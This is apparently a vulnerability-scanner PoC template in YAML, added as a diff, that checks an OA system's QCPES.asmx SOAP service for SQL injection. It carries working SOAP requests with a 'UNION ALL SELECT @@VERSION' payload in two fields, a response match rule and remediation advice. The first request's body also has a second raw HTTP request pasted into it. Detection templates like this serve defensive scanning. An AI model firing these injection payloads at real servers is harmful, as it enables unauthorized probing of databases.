@@ -1,0 +1,97 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1739
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /OA/PES/QCPES.asmx
+    Headers: |-
+      Content-Type: text/xml; charset=utf-8
+      SOAPAction: "http://tempuri.org/GetCode"
+    PostData: |-
+      <?xml version="1.0" encoding="utf-8"?>
+      <soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+      <soap:Body>
+      <GetCode xmlns="http://tempuri.org/">
+      <fk_parid>1' UNION ALL SELECT @@VERSION-- oCWH</fk_parid>
+      <value>1</value>
+      </GetCode>
+      </soap:Body>
+      </soap:Envelope>
+
+
+      POST /OA/PES/QCPES.asmx HTTP/1.1
+      Host:
+      Content-Type: text/xml; charset=utf-8
+      Content-Length: length
+      SOAPAction: "http://tempuri.org/GetValue"
+
+      <?xml version="1.0" encoding="utf-8"?>
+      <soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+      <soap:Body>
+      <GetValue xmlns="http://tempuri.org/">
+      <fk_parid>1</fk_parid>
+      <code>1' UNION ALL SELECT @@VERSION-- oCWH</code>
+      </GetValue>
+      </soap:Body>
+      </soap:Envelope>
+    AdditionalParams: ""
+    Remark: 探测请求：注入 @@version 回显向量
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: Microsoft SQL Server
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 全程云OA系统QCPES.asmx存在SQL注入漏洞
+    Description: |-
+      body="images/yipeoplehover.png"
+      注入 @@version 回显向量，响应命中 Microsoft SQL Server 版本串即判定；只读取数据库版本。
+      接口需鉴权或错误被吞掉时漏报。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: body="images/yipeoplehover.png"
+  en:
+    Name: OAQCPESasmxSQL SQL Injection (@@version Echo)
+    Description: |-
+      Injects an @@version echo vector; "Microsoft SQL Server" in the response confirms it. Only the DB version is read.
+      Misses on authenticated endpoints or swallowed errors.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: OAQCPESasmxSQL
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
